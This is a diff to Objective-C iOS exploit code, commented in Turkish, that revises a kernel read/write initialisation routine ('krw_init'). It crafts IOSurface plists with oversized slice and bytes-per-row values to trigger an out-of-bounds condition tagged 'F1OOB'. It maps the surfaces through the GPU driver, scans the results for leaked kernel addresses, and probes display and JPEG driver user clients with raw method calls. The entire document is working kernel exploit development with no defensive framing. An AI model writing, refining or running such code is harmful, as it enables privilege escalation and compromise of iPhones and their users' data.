@@ -97,10 +97,7 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSString *build_variant_xml(int64_t dataRegion,
-                                   int64_t headerRegion,
-                                   int64_t sliceCount,
-                                   int64_t bytesPerRow) {
+static NSString *build_bpr_xml(int64_t bytesPerRow) {
     return [NSString stringWithFormat:
             @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
             "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -112,20 +109,17 @@ static NSString *build_variant_xml(int64_t dataRegion,
             "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
             "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
             "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
-            "<key>IOSurfaceSliceCount</key><integer>%lld</integer>"
+            "<key>IOSurfaceSliceCount</key><integer>4</integer>"
             "<key>IOSurfacePlaneInfo</key><array><dict>"
             "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
             "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
             "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
             "<key>IOSurfacePlaneBytesPerRow</key><integer>%lld</integer>"
             "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
-            "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>%lld</integer>"
-            "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>%lld</integer>"
+            "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>16384</integer>"
+            "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>1073741824</integer>"
             "</dict></array></dict></plist>\n",
-            (long long)sliceCount,
-            (long long)bytesPerRow,
-            (long long)dataRegion,
-            (long long)headerRegion];
+            (long long)bytesPerRow];
 }
 
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
@@ -217,41 +211,38 @@ static uint64_t agx_map_sid(uint32_t sid,
     return ga;
 }
 
-/* Farkli alan: IOKit display/framebuffer servisleri ve Mach bootstrap servisleri */
-static void probe_alt_iokit_and_mach(void) {
-    const char *svcNames[] = {
-        "IOMobileFramebuffer",
-        "AppleMobileDisplayH14",
-        "IOGraphicsAccelerator",
-        "AppleJPEGDriver"
-    };
+/* Alternatif kanal: IOMobileFramebuffer ve AppleJPEGDriver salt-okunur sorgulari */
+static void probe_alt_service_queries(void) {
+    const char *svcNames[] = { "IOMobileFramebuffer", "AppleJPEGDriver" };
     for (size_t i = 0; i < sizeof(svcNames) / sizeof(svcNames[0]); i++) {
         io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(svcNames[i]));
-        if (!s) {
-            observer_log(@"[AltIOKit] %s bulunamadi", svcNames[i]);
-            continue;
-        }
+        if (!s) continue;
+
         io_connect_t c = 0;
         kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
-        observer_log(@"[AltIOKit] %s svc=0x%x openKr=0x%x conn=0x%x", svcNames[i], s, okr, c);
         if (okr == KERN_SUCCESS && c) {
+            uint64_t attrVal = 0;
+            kern_return_t akr = IOConnectGetAttr(c, "IOMFB_capability", &attrVal);
+            observer_log(@"[AltQuery:%s] GetAttr(IOMFB_capability) kr=0x%x val=0x%llx",
+                         svcNames[i], akr, attrVal);
+
+            uint64_t scalarOut[2] = {0};
+            uint32_t scalarOutCnt = 2;
+            uint8_t structOut[128] = {0};
+            size_t structOutSz = sizeof(structOut);
+            kern_return_t ckr = IOConnectCallMethod(c, 0, NULL, 0, NULL, 0,
+                                                      scalarOut, &scalarOutCnt,
+                                                      structOut, &structOutSz);
+            uint64_t s0 = scalarOut[0];
+            uint64_t s1 = scalarOut[1];
+            uint64_t w0 = *(uint64_t *)(structOut + 0);
+            uint64_t w1 = *(uint64_t *)(structOut + 8);
+            observer_log(@"[AltQuery:%s] sel0 kr=0x%x s=[0x%llx,0x%llx] st=[0x%llx,0x%llx] sz=0x%zx",
+                         svcNames[i], ckr, s0, s1, w0, w1, structOutSz);
+
             IOServiceClose(c);
         }
         IOObjectRelease(s);
-    }
-
-    const char *ports[] = {
-        "com.apple.windowserver.active",
-        "com.apple.backboard.systemappservices",
-        "com.apple.mobilegestalt.xpc"
-    };
-    for (size_t i = 0; i < sizeof(ports) / sizeof(ports[0]); i++) {
-        mach_port_t mp = MACH_PORT_NULL;
-        kern_return_t lkr = bootstrap_look_up(bootstrap_port, ports[i], &mp);
-        observer_log(@"[AltMach] %s -> kr=0x%x port=0x%x", ports[i], lkr, mp);
-        if (lkr == KERN_SUCCESS && MACH_PORT_VALID(mp)) {
-            mach_port_deallocate(mach_task_self(), mp);
-        }
     }
 }
 
@@ -332,7 +323,7 @@ int krw_init(void) {
         return KRW_SUCCESS;
     }
 
-    probe_alt_iokit_and_mach();
+    probe_alt_service_queries();
 
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
     if (!svc) {
@@ -361,18 +352,8 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    /* Tek turda 3 farkli F1OOB varyantini sirayla dene */
-    struct {
-        const char *tag;
-        int64_t dataRegion;
-        int64_t headerRegion;
-        int64_t sliceCount;
-        int64_t bytesPerRow;
-    } variants[] = {
-        { "dataRegion_2G",   2147483648LL, 1073741824LL, 4LL,          256LL },
-        { "sliceCount_high", 16384LL,      1073741824LL, 65536LL,      256LL },
-        { "bpr_large",       16384LL,      1073741824LL, 4LL,          16777216LL }
-    };
+    /* bytesPerRow esik degerleri: 4096, 65536, 1048576 */
+    int64_t bprCandidates[] = { 4096LL, 65536LL, 1048576LL };
 
     uint32_t chosenSid = 0;
     IOSurfaceRef chosenSurf = NULL;
@@ -383,11 +364,8 @@ int krw_init(void) {
     size_t chosenAlloc = 0;
     uint64_t foundKva = 0;
 
-    for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
-        NSString *xml = build_variant_xml(variants[i].dataRegion,
-                                          variants[i].headerRegion,
-                                          variants[i].sliceCount,
-                                          variants[i].bytesPerRow);
+    for (size_t i = 0; i < sizeof(bprCandidates) / sizeof(bprCandidates[0]); i++) {
+        NSString *xml = build_bpr_xml(bprCandidates[i]);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
         IOSurfaceRef s = sid ? IOSurfaceLookup(sid) : NULL;
@@ -399,8 +377,8 @@ int krw_init(void) {
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = sid ? agx_map_sid(sid, &ac, &span, &mapKr) : 0;
 
-        observer_log(@"[F1OOB:%s] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
-                     variants[i].tag, sid, vKr, alloc, ga, span, mapKr);
+        observer_log(@"[F1OOB:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
+                     (long long)bprCandidates[i], sid, vKr, alloc, ga, span, mapKr);
 
         uint64_t cand = extract_kva_candidate(ga);
         if (cand != 0 && foundKva == 0) {
@@ -425,7 +403,7 @@ int krw_init(void) {
     }
 
     if (!chosenSid || !chosenSurf) {
-        observer_log(@"F1OOB varyant yüzey oluşturulamadı.");
+        observer_log(@"F1OOB bpr varyant yüzey oluşturulamadı.");
         return KRW_ERR_SURFACE_CREATE;
     }
 
